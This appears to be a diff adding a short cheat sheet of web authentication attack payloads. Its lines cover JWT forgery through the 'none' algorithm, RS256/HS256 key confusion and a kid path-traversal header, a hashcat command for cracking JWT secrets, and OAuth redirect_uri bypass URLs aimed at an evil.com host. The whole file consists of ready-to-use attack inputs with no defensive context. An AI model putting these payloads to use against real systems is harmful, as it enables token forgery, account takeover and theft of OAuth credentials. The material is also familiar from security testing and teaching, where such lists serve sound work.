@@ -1,0 +1,9 @@
+# JWT
+{"alg":"none","typ":"JWT"}
+alg confusion: sign RS256 token using the public key as HS256 secret
+{"alg":"HS256","kid":"../../../dev/null"}
+hashcat -a 0 -m 16500 token.jwt wordlist.txt
+# OAuth redirect_uri bypass
+https://target.com.evil.com/cb
+https://target/cb/../../evil
+https://evil.com\@target/cb
